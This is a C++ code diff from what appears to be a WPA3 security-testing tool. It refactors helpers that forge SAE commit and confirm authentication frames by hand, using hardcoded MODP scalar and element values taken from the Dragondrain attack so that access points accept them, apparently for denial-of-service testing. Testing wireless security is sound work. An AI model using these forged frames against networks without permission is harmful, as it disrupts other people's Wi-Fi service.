@@ -1,11 +1,11 @@
 #include "attacks/sae_helper.h"
+#include <array>
+#include <cstring>
 #include "attacks/DoS_hard/dos_helpers.h"
-#include "attacks/mc_mitm/MonitorSocket.h"
-#include "attacks/mc_mitm/wifi_util.h"
 #include "logger/error_log.h"
 #include "net_parser/dot11_defs.h"
+#include "net_parser/radiotap_defs.h"
 using namespace std;
-using namespace Tins;
 namespace wpa3_tester::sae_helper {
 string bytes_to_hex(const vector<uint8_t> &bytes) {
 	if(bytes.empty()) return "(empty)";
@@ -92,26 +92,51 @@ optional<SAEPair> parse_sae_commit(const frame_raw_t &frame_rt) {
 	}
 	return frame;
 }
-RadioTap make_sae_commit(const MacAddr &ap_mac, const MacAddr &sta_mac, const SAEPair &sae_params) {
+static frame_raw_t build_auth_frame(const MacAddr &dst, const MacAddr &src,
+	uint16_t auth_seq, uint16_t status, const vector<uint8_t> &body) {
+	// Radiotap: version(1) pad(1) it_len(2) it_present(4) TX_FLAGS(2)
+	// it_present bit 15 = TX_FLAGS; TX_FLAGS at offset 8 (2-byte aligned)
+	static constexpr array<uint8_t, 10> rt_hdr = {
+		0x00, 0x00,             // version, pad
+		0x0A, 0x00,             // it_len = 10 (LE)
+		0x00, 0x80, 0x00, 0x00, // it_present: bit 15 (TX_FLAGS)
+		static_cast<uint8_t>(radiotap::TX_DEFAULT),
+		static_cast<uint8_t>(radiotap::TX_DEFAULT >> 8),
+	};
+	dot11::MgmtHdr hdr{};
+	hdr.fc = static_cast<uint16_t>(dot11::MGMT_AUTH << dot11::FC_SUBTYPE_SHIFT);
+	hdr.dur = 0;
+	memcpy(hdr.addr1, dst.bytes.data(), MacAddr::len);
+	memcpy(hdr.addr2, src.bytes.data(), MacAddr::len);
+	memcpy(hdr.addr3, dst.bytes.data(), MacAddr::len);
+	hdr.seq_ctrl = 0;
+	const array<uint8_t, dot11::AUTH_FIXED_SIZE> auth_fixed = {
+		static_cast<uint8_t>(dot11::AUTH_ALG_SAE),
+		static_cast<uint8_t>(dot11::AUTH_ALG_SAE >> 8),
+		static_cast<uint8_t>(auth_seq),
+		static_cast<uint8_t>(auth_seq >> 8),
+		static_cast<uint8_t>(status),
+		static_cast<uint8_t>(status >> 8),
+	};
+	frame_raw_t frame;
+	frame.reserve(rt_hdr.size() + sizeof(hdr) + auth_fixed.size() + body.size());
+	frame.insert(frame.end(), rt_hdr.begin(), rt_hdr.end());
+	frame.insert(frame.end(), reinterpret_cast<const uint8_t *>(&hdr),
+		reinterpret_cast<const uint8_t *>(&hdr) + sizeof(hdr));
+	frame.insert(frame.end(), auth_fixed.begin(), auth_fixed.end());
+	frame.insert(frame.end(), body.begin(), body.end());
+	return frame;
+}
+frame_raw_t make_sae_commit(const MacAddr &ap_mac, const MacAddr &sta_mac, const SAEPair &sae_params) {
 	if(!sae_params.is_valid()) throw run_err("invalid combinations of sae params");
-	Dot11Authentication auth(tins_mac(ap_mac), tins_mac(sta_mac));
-	auth.addr3(tins_mac(ap_mac));
-	auth.auth_algorithm(dot11::AUTH_ALG_SAE);
-	auth.auth_seq_number(sae_defs::SAE_COMMIT_SEQ);
-	auth.status_code(sae_params.status);
-	// group 19 (P-256) | optional ACM token | dummy scalar | dummy element
 	vector<uint8_t> payload;
 	payload.reserve(2 + sae_params.token.size() + sae_params.scalar.size() + sae_params.element.size());
-	payload.insert(payload.end(), {static_cast<uint8_t>(sae_params.group_id),
-	                               static_cast<uint8_t>(sae_params.group_id >> 8)});
+	payload.push_back(static_cast<uint8_t>(sae_params.group_id));
+	payload.push_back(static_cast<uint8_t>(sae_params.group_id >> 8));
 	payload.insert(payload.end(), sae_params.token.begin(), sae_params.token.end());
 	payload.insert(payload.end(), sae_params.scalar.begin(), sae_params.scalar.end());
 	payload.insert(payload.end(), sae_params.element.begin(), sae_params.element.end());
-	auth.inner_pdu(RawPDU(payload));
-	RadioTap rt{};
-	rt.tx_flags(radiotap::TX_NOACK | radiotap::TX_ORDER);
-	rt.inner_pdu(auth);
-	return rt;
+	return build_auth_frame(ap_mac, sta_mac, sae_defs::SAE_COMMIT_SEQ, sae_params.status, payload);
 }
 // Hardcoded scalar+element for MODP groups 22/23/24 from dragontime.c (vanhoefm/dragondrain-and-time).
 // AP validates element in [2, p-2]; these are proven-valid values - random bytes would likely fail.
@@ -210,21 +235,13 @@ static constexpr uint8_t MODP_G24_ELEMENT[256] = {
 	0x29, 0x34, 0x76, 0x7c, 0x46, 0x2b, 0xe7, 0xb6, 0xd0, 0x86, 0x01, 0xbd, 0x27, 0x64, 0x08, 0xbe,
 	0x6a, 0xaa, 0x31, 0x90, 0xc6, 0x99, 0x61, 0x06, 0xdf, 0x1f, 0x0a, 0x54, 0x78, 0xd5, 0xba, 0x91,
 };
-RadioTap make_sae_confirm(const MacAddr &ap_mac, const MacAddr &sta_mac) {
-	Dot11Authentication auth(tins_mac(ap_mac), tins_mac(sta_mac));
-	auth.addr3(tins_mac(ap_mac));
-	auth.auth_algorithm(dot11::AUTH_ALG_SAE);
-	auth.auth_seq_number(sae_defs::SAE_CONFIRM_SEQ);
-	auth.status_code(dot11::STATUS_SUCCESS);
+frame_raw_t make_sae_confirm(const MacAddr &ap_mac, const MacAddr &sta_mac) {
 	// SC (2 bytes) + verifier (32 bytes zeros - garbage, AP will reject but still process)
 	const size_t conf_size = sizeof(sae_defs::SaeSeq) + sae_defs::group_params.at(sae_defs::P256).scalar_len;
-	auth.inner_pdu(RawPDU(frame_raw_t(conf_size, 0)));
-	RadioTap rt{};
-	rt.tx_flags(radiotap::TX_NOACK | radiotap::TX_ORDER);
-	rt.inner_pdu(auth);
-	return rt;
+	const vector<uint8_t> payload(conf_size, 0);
+	return build_auth_frame(ap_mac, sta_mac, sae_defs::SAE_CONFIRM_SEQ, dot11::STATUS_SUCCESS, payload);
 }
-RadioTap make_modp_commit(const MacAddr &ap_mac, const MacAddr &sta_mac, sae_defs::SaeGroup group_id) {
+frame_raw_t make_modp_commit(const MacAddr &ap_mac, const MacAddr &sta_mac, sae_defs::SaeGroup group_id) {
 	SAEPair p;
 	p.group_id = group_id;
 	p.status = dot11::STATUS_SUCCESS;
